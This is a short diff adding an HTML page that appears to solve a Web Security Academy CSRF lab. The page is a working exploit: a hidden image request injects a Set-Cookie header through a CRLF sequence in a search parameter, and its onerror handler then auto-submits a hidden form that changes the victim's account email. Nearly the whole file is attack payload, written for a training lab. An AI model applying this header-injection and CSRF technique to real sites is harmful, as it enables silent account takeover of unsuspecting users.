@@ -1,0 +1,16 @@
+<html>
+
+<body>
+    <h1>Hello World</h1>
+    <form action="https://0a5000ee04c73203809903b000460048.web-security-academy.net/my-account/change-email"
+        method="post">
+        <input type="hidden" name="email" value="test3@test.ca">
+        <input type="hidden" name="csrf" value="456">
+    </form>
+
+    <img style="display: none;"
+        src="https://0a5000ee04c73203809903b000460048.web-security-academy.net/?search=blog%0d%0aSet-Cookie:%20csrf=456%3b%20SameSite=None"
+        onerror="document.forms[0].submit()">
+</body>
+
+</html>
